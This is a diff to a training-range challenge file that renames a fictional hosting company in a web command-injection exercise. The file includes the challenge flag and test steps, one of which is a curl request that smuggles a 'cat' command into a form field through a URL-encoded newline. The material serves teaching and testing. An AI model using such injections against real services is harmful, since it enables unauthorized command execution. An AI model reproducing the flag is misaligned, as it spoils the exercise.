@@ -1,4 +1,4 @@
-title: TrueNorth Hosting - Filtered Injection
+title: Trailline - Filtered Injection
 category: web
 difficulty: intermediate
 estimated_time: 45
@@ -20,7 +20,7 @@ learning_concepts:
   - "web application security"
   - "HTTP request and response"
   - "attack surface mapping"
-  - "truenorth hosting - filtered injection"
+  - "trailline hosting - filtered injection"
   - "web application that filters user input before"
 competency_tags:
   - "web.filtered_injection"
@@ -51,7 +51,7 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: "TrueNorth Hosting's DNS lookup tool filters common shell metacharacters but misses newline injection. Bypass the filter using URL-encoded newlines to execute arbitrary commands and recover the flag."
+description: "Trailline's DNS lookup tool filters common shell metacharacters but misses newline injection. Bypass the filter using URL-encoded newlines to execute arbitrary commands and recover the flag."
 
 randomize_ip_offsets: true
 visibility: course
@@ -59,7 +59,7 @@ week: 6
 flag: "OCR{f1lt3r_byp4ss_pwn3d}"
 
 scenario: |
-  TrueNorth Hosting provides managed DNS and hosting services for small businesses.
+  Trailline provides managed DNS and hosting services for small businesses.
   Their customer portal includes a DNS lookup tool that lets users check domain
   records directly from the browser.
 
@@ -105,7 +105,7 @@ workbook: "wiki/range/webpt/CH_WEB02B_API_And_Injection/04_Filtered_Injection/"
 topology:
   nodes:
     - id: "webapp"
-      label: "TrueNorth Server"
+      label: "Trailline Server"
       type: "server"
       ip_offset: "22"
       ports: [80]
@@ -123,7 +123,7 @@ defensive_takeaways: "Blocklist filtering is not a reliable defence against comm
 test:
   steps:
     - name: "Web application responds"
-      command: "curl -s http://{target.webapp}/ | grep -ci 'truenorth' | awk '{print ($1>=1)?\"ok\":\"none\"}'"
+      command: "curl -s http://{target.webapp}/ | grep -ci 'trailline' | awk '{print ($1>=1)?\"ok\":\"none\"}'"
       expect: "ok"
 
     - name: "Normal DNS lookup works"
@@ -135,7 +135,7 @@ test:
       expect: "1"
 
     - name: "Extract token 1 via newline injection"
-      command: "curl -s -d 'domain=example.com%0acat /opt/truenorth/hidden_config/token1.txt' http://{target.webapp}/lookup | grep -oE 'f1lt3r_byp4ss' | head -1"
+      command: "curl -s -d 'domain=example.com%0acat /opt/trailline/hidden_config/token1.txt' http://{target.webapp}/lookup | grep -oE 'f1lt3r_byp4ss' | head -1"
       expect: "f1lt3r_byp4ss"
 
     - name: "Extract token 2 via newline injection"
